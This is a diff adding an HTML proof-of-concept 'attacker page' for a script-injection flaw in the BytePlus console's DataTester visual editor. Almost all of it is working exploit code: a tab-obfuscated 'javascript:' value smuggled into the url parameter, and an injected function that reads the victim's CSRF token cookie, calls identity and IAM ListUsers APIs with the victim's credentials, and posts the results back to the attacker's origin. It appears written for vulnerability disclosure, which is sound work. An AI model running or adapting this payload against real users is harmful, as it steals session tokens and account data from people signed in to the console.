@@ -1,0 +1,35 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: DataTester visual editor url parameter</title></head>
+<body style="font-family:sans-serif;padding:1.5em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: a link runs this page's JavaScript in the signed-in BytePlus console through the <code>url</code> parameter of the DataTester visual editor. The script makes two read-only API calls. Use your own test account. The answers are only shown on this page; nothing is stored or sent anywhere.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all;font-size:1.1em"></pre>
+<script>
+var ORIGIN = 'https://console.byteplus.com';
+// Runs in the victim's signed-in console
+function injected(attacker) {
+  var csrf = (document.cookie.match(/(?:^|; )csrfToken=([^;]+)/) || [])[1];
+  function get(path) {
+    return fetch(path, { credentials: 'include', headers: { 'X-Csrf-Token': csrf } }).then(function (r) { return r.text(); });
+  }
+  Promise.all([
+    get('/signin/status/identity'),
+    get('/api/top/iam/ap-southeast-1/2018-01-01/ListUsers?Limit=1')
+  ]).then(function (a) {
+    top.opener.postMessage({ poc: 1, ranOn: top.location.href.split('#')[0], domain: document.domain, csrfToken: csrf, identity: a[0], users: a[1] }, attacker);
+    alert(document.domain);
+  });
+}
+var CODE = '(' + injected + ')(' + JSON.stringify(location.origin) + ')';
+var LINK = ORIGIN + '/datatester/app/0/permission-portal/0/visual-editor/version/0?page_id=0' +
+  '&url=java%09script:setTimeout(unescape(parent.location.hash.slice(1)))#' + encodeURIComponent(CODE);
+document.getElementById('go').onclick = function () { window.open(LINK); };
+window.addEventListener('message', function (e) {
+  if (e.origin !== ORIGIN || !e.data || !e.data.poc) return;
+  document.getElementById('log').textContent = 'Received from ' + e.origin + '\n\nranOn: ' + e.data.ranOn + '\n\ndocument.domain: ' + e.data.domain +
+    '\n\ncsrfToken: ' + e.data.csrfToken + '\n\n/signin/status/identity:\n' + e.data.identity + '\n\nListUsers:\n' + e.data.users;
+});
+</script>
+</body></html>
